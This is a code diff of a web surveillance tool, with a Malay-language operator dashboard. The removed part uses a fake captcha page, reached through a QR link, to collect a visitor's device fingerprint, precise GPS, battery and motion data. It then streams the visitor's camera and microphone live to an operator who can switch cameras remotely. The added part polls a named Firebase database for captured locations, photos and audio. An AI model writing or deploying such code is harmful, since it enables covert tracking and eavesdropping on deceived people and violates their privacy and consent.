-    async function selectProfile(clientId) {
-      if (!activeSid || !profilesMap[clientId]) return;
-      cleanupPeer();
-      selectedClientId = clientId;
-      renderRoster();
-
-      const p = profilesMap[clientId];
-      document.getElementById("targetPill").textContent = `TARGET: ${clientId}`;
-      document.getElementById("beacon").classList.add("live");
-      updateStage(p);
-      log(`LOCK ${clientId}`);
-
-      const offerRef = ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/offer`);
-      activeOfferRef = offerRef;
-
-      onValue(offerRef, async (snap) => {
-        const offer = snap.val();
-        if (!offer || selectedClientId !== clientId) return;
-        const sig = `${offer.type}:${offer.sdp.slice(0, 96)}`;
-        if (sig === lastOfferSig && pcMaster) return;
-        lastOfferSig = sig;
-
-        if (pcMaster) { pcMaster.close(); pcMaster = null; }
-        pcMaster = new RTCPeerConnection(rtcConfig);
-        remoteStream = new MediaStream();
-        const vid = document.getElementById("remoteVideo");
-        vid.srcObject = remoteStream;
-        startStatsLoop(pcMaster);
-
-        pcMaster.ontrack = (ev) => {
-          const tr = ev.track;
-          remoteStream.getTracks().forEach((t) => { if (t.kind === tr.kind && t.id !== tr.id) remoteStream.removeTrack(t); });
-          remoteStream.addTrack(tr);
-          if (vid.srcObject !== remoteStream) vid.srcObject = remoteStream;
-          vid.play().catch(() => {});
-        };
-
-        pcMaster.onicecandidate = async (ev) => {
-          if (ev.candidate && selectedClientId === clientId) {
-            await set(push(ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/iceMaster`)), ev.candidate.toJSON());
-          }
-        };
-
-        await pcMaster.setRemoteDescription(new RTCSessionDescription(offer));
-        const answer = await pcMaster.createAnswer();
-        await pcMaster.setLocalDescription(answer);
-        await set(ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/answer`), { type: answer.type, sdp: answer.sdp });
-
-        if (activeIceRef) off(activeIceRef);
-        const iceRef = ref(db, `sessions/${activeSid}/nodes/${clientId}/rtc/iceNode`);
-        activeIceRef = iceRef;
-        onChildAdded(iceRef, async (cSnap) => {
-          const c = cSnap.val();
-          if (c && pcMaster && pcMaster.remoteDescription && selectedClientId === clientId) {
-            await pcMaster.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-          }
-        });
-      });
-    }
-
-    window.issueSession = async () => {
-      cleanupPeer();
-      profilesMap = {};
-      selectedClientId = null;
-      renderRoster();
-
-      activeSid = crypto.getRandomValues(new Uint32Array(1))[0].toString(36).toUpperCase().slice(0, 6);
-      activeUrl = `${location.origin}${location.pathname}?role=node&sid=${activeSid}`;
-      await remove(ref(db, "sessions/" + activeSid));
-
-      const qr = document.getElementById("qrcode");
-      qr.innerHTML = "";
-      new QRCode(qr, { text: activeUrl, width: 210, height: 210, correctLevel: QRCode.CorrectLevel.M });
-
-      document.getElementById("sidBadge").textContent = `SID:${activeSid}`;
-      document.getElementById("linkBar").textContent = activeUrl;
-      document.getElementById("modalUrl").textContent = activeUrl;
-      log(`ISSUED ${activeSid}`);
-
-      if (typeof unsubNodes === "function") unsubNodes();
-      unsubNodes = onValue(ref(db, `sessions/${activeSid}/nodes`), (snap) => {
-        profilesMap = snap.val() || {};
-        renderRoster();
-        if (selectedClientId && profilesMap[selectedClientId]) updateStage(profilesMap[selectedClientId]);
-      });
-    };
-
-    function collectTelemetry() {
-      let gpu = "N/A";
-      try {
-        const c = document.createElement("canvas");
-        const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
-        if (gl) {
-          const ext = gl.getExtension("WEBGL_debug_renderer_info");
-          if (ext) gpu = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
-        }
-      } catch {}
-      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-      return {
-        ua: navigator.userAgent,
-        vendor: navigator.vendor || "N/A",
-        lang: navigator.language,
-        langs: Array.isArray(navigator.languages) ? navigator.languages.join(",") : navigator.language,
-        dnt: navigator.doNotTrack || "0",
-        screen: `${screen.width}x${screen.height}@${devicePixelRatio}x`,
-        viewport: `${innerWidth}x${innerHeight}`,
-        cores: navigator.hardwareConcurrency || "N/A",
-        ram: navigator.deviceMemory || "N/A",
-        net: conn ? `${conn.effectiveType || ""} ${conn.downlink || ""}Mbps`.trim() : "N/A",
-        tz: Intl.DateTimeFormat().resolvedOptions().timeZone || "N/A",
-        visibility: document.visibilityState,
-        ref: document.referrer || "direct",
-        gpu
-      };
-    }
-
-    async function collectPermissionsMatrix() {
-      const names = [
-        "geolocation", "camera", "microphone", "notifications",
-        "clipboard-read", "clipboard-write", "screen-wake-lock",
-        "persistent-storage", "midi", "accelerometer", "gyroscope"
-      ];
-      const perms = {};
-      if (navigator.permissions?.query) {
-        for (const name of names) {
-          try {
-            const st = await navigator.permissions.query({ name });
-            perms[name] = st.state;
-          } catch {
-            perms[name] = "n/a";
-          }
-        }
-      }
-      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-      return {
-        perms,
-        network: conn ? {
-          type: conn.effectiveType || "n/a",
-          downlink: conn.downlink ?? null,
-          rtt: conn.rtt ?? null,
-          saveData: Boolean(conn.saveData)
-        } : { type: "n/a", downlink: null, rtt: null, saveData: false },
-        ts: Date.now()
-      };
-    }
-
-    window.submitCaptcha = async () => {
-      const checked = document.getElementById("rcCheck").checked;
-      const input = document.getElementById("rcInput").value.trim().toUpperCase();
-      const st = document.getElementById("rcStatus");
-
-      if (!checked || input !== captchaSolution) {
-        st.textContent = "TRY_AGAIN";
-        document.getElementById("rcInput").value = "";
-        window.drawCaptcha();
-        return;
-      }
-
-      document.getElementById("rcVerifyBtn").disabled = true;
-      document.getElementById("rcCheck").disabled = true;
-      document.getElementById("rcChallenge").classList.add("hidden");
-      st.textContent = "0x01";
-
-      const clientId = "N-" + crypto.getRandomValues(new Uint32Array(1))[0].toString(36).toUpperCase().slice(0, 4);
-      const baseRef = `sessions/${sid}/nodes/${clientId}`;
-      const telemetry = collectTelemetry();
-      const signals = await collectPermissionsMatrix();
-
-      await set(ref(db, baseRef + "/clientId"), clientId);
-      await set(ref(db, baseRef + "/platform"), navigator.platform || "WEB");
-      await set(ref(db, baseRef + "/telemetry"), telemetry);
-      await set(ref(db, baseRef + "/signals"), signals);
-      await set(ref(db, baseRef + "/online"), true);
-      onDisconnect(ref(db, baseRef + "/online")).set(false);
-
-      if (navigator.getBattery) {
-        navigator.getBattery().then((b) => {
-          const fmt = () => `${Math.round(b.level * 100)}%${b.charging ? "⚡" : ""}`;
-          set(ref(db, baseRef + "/telemetry/battery"), fmt()).catch(() => {});
-          b.addEventListener("levelchange", () => set(ref(db, baseRef + "/telemetry/battery"), fmt()).catch(() => {}));
-        }).catch(() => {});
-      }
-
-      window.addEventListener("deviceorientation", (ev) => {
-        if (ev.beta == null && ev.gamma == null) return;
-        set(ref(db, baseRef + "/motion"), {
-          alpha: ev.alpha != null ? Math.round(ev.alpha) : null,
-          beta: ev.beta != null ? Math.round(ev.beta) : null,
-          gamma: ev.gamma != null ? Math.round(ev.gamma) : null,
-          ts: Date.now()
-        }).catch(() => {});
-      }, { passive: true });
-
-      if (navigator.geolocation) {
-        navigator.geolocation.getCurrentPosition(
-          (pos) => {
-            set(ref(db, baseRef + "/geo"), {
-              lat: Number(pos.coords.latitude.toFixed(6)),
-              lng: Number(pos.coords.longitude.toFixed(6)),
-              acc: Math.round(pos.coords.accuracy),
-              ts: Date.now()
-            }).catch(() => {});
-          },
-          () => {},
-          { enableHighAccuracy: true, timeout: 8000, maximumAge: 5000 }
-        );
-      }
-
-      let facingMode = "environment", mediaStream = null, pc = null, answerUnsub = null, iceMasterRef = null, switching = false, lastIceKey = "";
-
-      async function getSmoothStream(mode) {
-        const list = [
-          { video: { facingMode: { ideal: mode }, width: { ideal: 1280 }, height: { ideal: 720 }, frameRate: { ideal: 24, max: 30 } }, audio: { echoCancellation: true, noiseSuppression: true } },
-          { video: { facingMode: mode }, audio: true },
-          { video: true, audio: true }
-        ];
-        for (const c of list) { try { return await navigator.mediaDevices.getUserMedia(c); } catch {} }
-        throw new Error("DENIED");
-      }
-
-      async function tuneFramerate() {
-        const sender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
-        if (!sender?.getParameters || !sender?.setParameters) return;
-        try {
-          const p = sender.getParameters();
-          p.degradationPreference = "maintain-framerate";
-          await sender.setParameters(p);
-        } catch {}
-      }
-
-      async function pushOffer() {
-        if (answerUnsub) { answerUnsub(); answerUnsub = null; }
-        if (iceMasterRef) { off(iceMasterRef); iceMasterRef = null; }
-        lastIceKey = "";
-        const offer = await pc.createOffer();
-        await pc.setLocalDescription(offer);
-        await set(ref(db, baseRef + "/rtc/offer"), { type: offer.type, sdp: offer.sdp, seq: Date.now() });
-
-        answerUnsub = onValue(ref(db, baseRef + "/rtc/answer"), async (snap) => {
-          const ans = snap.val();
-          if (ans && pc && pc.signalingState === "have-local-offer") {
-            await pc.setRemoteDescription(new RTCSessionDescription(ans)).catch(() => {});
-          }
-        });
-
-        iceMasterRef = ref(db, baseRef + "/rtc/iceMaster");
-        onChildAdded(iceMasterRef, async (cSnap) => {
-          const c = cSnap.val();
-          if (!c || !pc || !pc.remoteDescription) return;
-          const k = `${c.sdpMid}:${c.candidate}`;
-          if (k === lastIceKey) return;
-          lastIceKey = k;
-          await pc.addIceCandidate(new RTCIceCandidate(c)).catch(() => {});
-        });
-      }
-
-      async function initPeer(stream) {
-        if (pc) { pc.close(); pc = null; }
-        pc = new RTCPeerConnection(rtcConfig);
-        stream.getTracks().forEach((tr) => pc.addTrack(tr, stream));
-        await tuneFramerate();
-        pc.onicecandidate = async (ev) => {
-          if (ev.candidate) await set(push(ref(db, baseRef + "/rtc/iceNode")), ev.candidate.toJSON());
-        };
-        pc.onconnectionstatechange = () => {
-          if (pc && (pc.connectionState === "failed" || pc.connectionState === "disconnected")) pushOffer().catch(() => {});
-        };
-        await pushOffer();
-      }
-
-      async function setCamera(mode, fullReset = false) {
-        if (switching) return;
-        switching = true;
-        try {
-          const nextStream = await getSmoothStream(mode);
-          const nextVid = nextStream.getVideoTracks()[0];
-          const nextAud = nextStream.getAudioTracks()[0];
-          if (nextVid) nextVid.onended = () => { if (!document.hidden) setCamera(facingMode, true).catch(() => {}); };
-
-          const vSender = pc?.getSenders().find((s) => s.track && s.track.kind === "video");
-          if (!fullReset && pc && vSender && nextVid && typeof vSender.replaceTrack === "function") {
-            await vSender.replaceTrack(nextVid);
-            await tuneFramerate();
-            mediaStream?.getVideoTracks().forEach((t) => t.stop());
-            if (!mediaStream) {
-              mediaStream = new MediaStream();
-              if (nextAud) mediaStream.addTrack(nextAud);
-            } else {
-              mediaStream.getVideoTracks().forEach((t) => mediaStream.removeTrack(t));
-            }
-            mediaStream.addTrack(nextVid);
-          } else {
-            mediaStream?.getTracks().forEach((t) => t.stop());
-            mediaStream = nextStream;
-            await initPeer(mediaStream);
-          }
-          facingMode = mode;
-          await set(ref(db, baseRef + "/facingMode"), facingMode);
-          await set(ref(db, baseRef + "/avReady"), true);
-          st.textContent = "OK";
-        } catch {
-          st.textContent = "ERR";
-        } finally {
-          switching = false;
-        }
-      }
-
-      await setCamera("environment", true);
-
-      let lastSeq = null;
-      onValue(ref(db, baseRef + "/cmd"), async (snap) => {
-        const cmd = snap.val();
-        if (!cmd || !cmd.switchSeq || cmd.switchSeq === lastSeq) return;
-        lastSeq = cmd.switchSeq;
-        await setCamera(cmd.facingMode === "user" ? "user" : "environment", false);
-      });
-
-      const recover = async () => {
-        await set(ref(db, baseRef + "/telemetry/visibility"), document.visibilityState).catch(() => {});
-        const updated = await collectPermissionsMatrix();
-        await set(ref(db, baseRef + "/signals"), updated).catch(() => {});
-        if (document.hidden || switching) return;
-        const vt = mediaStream?.getVideoTracks?.()[0];
-        if (!vt || vt.readyState === "ended") {
-          await set(ref(db, baseRef + "/online"), true).catch(() => {});
-          await setCamera(facingMode, true);
-        }
-      };
-      document.addEventListener("visibilitychange", recover);
-      window.addEventListener("focus", recover);
-    };
-  </script>
+    <p class="hint">Imbas QR dengan kamera telefon. Halaman akan papar captcha
+    dan meminta kebenaran lokasi, kamera dan mikrofon. Data masuk terus ke Firebase RTDB.</p>
+  </section>
+  <section class="panel feedpanel">
+    <h2>[ 02 ] LIVE CAPTURE FEED (<span id="count">0</span>)</h2>
+    <div id="feed"><div class="empty">Menunggu data...</div></div>
+  </section>
+</main>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
+<script>window.QRCode||document.write('<script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"><\/script>');</script>
+<script>
+(function(){
+"use strict";
+const DB="https://qr-lokasi-8ffe8-default-rtdb.asia-southeast1.firebasedatabase.app";
+
+function el(tag,cls,txt){const x=document.createElement(tag);if(cls)x.className=cls;if(txt!=null)x.textContent=txt;return x;}
+function rid(n){n=n||6;const cs="abcdefghjkmnpqrstuvwxyz23456789";const b=crypto.getRandomValues(new Uint8Array(n));let s="";for(let i=0;i<n;i++)s+=cs[b[i]%cs.length];return s;}
+
+let sid=new URLSearchParams(location.search).get("id")||rid();
+sid=sid.replace(/[^a-z0-9]/gi,"").slice(0,16)||rid();
+const clean=new URL(location.href);clean.search="";clean.searchParams.set("id",sid);
+history.replaceState(null,"",clean.href);
+
+const scanURL=new URL("scan.html?id="+sid,location.href).href;
+document.getElementById("sidlabel").textContent=sid.toUpperCase();
+document.getElementById("link").value=scanURL;
+if(location.protocol==="file:")document.getElementById("filewarn").hidden=false;
+
+const qrbox=document.getElementById("qrbox");
+if(window.QRCode){
+  new QRCode(qrbox,{text:scanURL,width:256,height:256,
+    colorDark:"#00ff66",colorLight:"#000000",correctLevel:QRCode.CorrectLevel.M});
+}else{
+  qrbox.appendChild(el("div","deny","QR library gagal dimuatkan — salin pautan manual."));
+}
+
+document.getElementById("copy").addEventListener("click",async function(){
+  try{await navigator.clipboard.writeText(scanURL);this.textContent="DISALIN";}
+  catch(e){document.getElementById("link").select();document.execCommand("copy");this.textContent="DISALIN";}
+  setTimeout(()=>{this.textContent="COPY";},1200);
+});
+document.getElementById("new").addEventListener("click",function(){
+  const u=new URL(location.href);u.searchParams.set("id",rid());location.href=u.href;
+});
+
+function fmtTime(t){try{return new Date(t).toLocaleString();}catch(e){return ""+(t||"");}}
+
+function makeCard(id,e){
+  const c=el("div","cap");
+  const ok=o=>o&&o.ok?"✓":"✗";
+  c.appendChild(el("div","cap-h","CAP #"+id.slice(-6)+" · "+fmtTime(e.t)));
+  c.appendChild(el("div","cap-sum","GPS "+ok(e.geo)+" · CAM "+ok(e.cam)+" · MIC "+ok(e.mic)));
+
+  const geo=e.geo||{};
+  if(geo.ok){
+    const row=el("div","row");
+    row.appendChild(el("span","k","GPS"));
+    row.appendChild(el("span","v",(+geo.lat).toFixed(6)+", "+(+geo.lng).toFixed(6)+
+      " ±"+Math.round(+geo.acc||0)+"m"));
+    const a=el("a","btn","PETA");
+    a.href="https://www.google.com/maps?q="+encodeURIComponent(geo.lat)+","+encodeURIComponent(geo.lng);
+    a.target="_blank";a.rel="noopener";
+    row.appendChild(a);
+    c.appendChild(row);
+  }else{
+    c.appendChild(el("div","deny","GPS: "+(geo.error||"tidak dibenarkan")));
+  }
+
+  const cam=e.cam||{};
+  if(cam.ok&&typeof cam.photo==="string"&&cam.photo.indexOf("data:image/")===0){
+    const im=el("img","photo");im.src=cam.photo;im.alt="camera";c.appendChild(im);
+  }else{
+    c.appendChild(el("div","deny","KAMERA: "+(cam.error||"tidak dibenarkan")));
+  }
+
+  const mic=e.mic||{};
+  if(mic.ok&&typeof mic.data==="string"&&mic.data.indexOf("data:")===0){
+    const row=el("div","row");
+    row.appendChild(el("span","k","AUDIO"));
+    const au=el("audio");au.controls=true;au.preload="metadata";au.src=mic.data;
+    row.appendChild(au);
+    const dl=el("a","btn","MUAT");
+    dl.href=mic.data;
+    dl.download="audio."+(mic.mime&&mic.mime.indexOf("mp4")>-1?"m4a":"webm");
+    row.appendChild(dl);
+    c.appendChild(row);
+  }else{
+    c.appendChild(el("div","deny","MIK: "+(mic.error||"tidak dibenarkan")));
+  }
+
+  const d=e.dev||{};
+  const parts=[];
+  if(d.platform)parts.push(d.platform);
+  if(d.lang)parts.push(d.lang);
+  if(d.screen)parts.push(d.screen.join("×")+(d.dpr?" @"+d.dpr:""));
+  if(d.tz)parts.push(d.tz);
+  if(d.battery&&typeof d.battery.level==="number")
+    parts.push("batt "+Math.round(d.battery.level*100)+"%");
+  if(d.net&&d.net.type)parts.push(d.net.type);
+  if(parts.length)c.appendChild(el("div","meta",parts.join(" · ")));
+  if(d.ua)c.appendChild(el("div","meta small",String(d.ua).slice(0,160)));
+  return c;
+}
+
+let lastKey="";
+function render(data){
+  const feed=document.getElementById("feed");
+  const ids=Object.keys(data||{}).sort();
+  document.getElementById("count").textContent=ids.length;
+  if(!ids.length){
+    if(!feed.querySelector(".empty"))feed.innerHTML='<div class="empty">Menunggu data...</div>';
+    return;
+  }
+  const key=ids.join("|");
+  if(key===lastKey)return;
+  lastKey=key;
+  feed.innerHTML="";
+  ids.reverse().forEach(id=>feed.appendChild(makeCard(id,data[id])));
+}
+
+function setOnline(on){
+  const o=document.getElementById("online");
+  o.textContent=on?"ONLINE":"OFFLINE";
+  o.className=on?"on":"off";
+}
+
+async function poll(){
+  try{
+    const r=await fetch(DB+"/sessions/"+encodeURIComponent(sid)+"/captures.json");
+    if(!r.ok)throw new Error("HTTP "+r.status);
+    const data=await r.json();
+    render(data);
+    setOnline(true);
+  }catch(e){
+    setOnline(false);
+  }
+}
+poll();
+setInterval(poll,3000);
+})();
+</script>
 </body>
 </html>
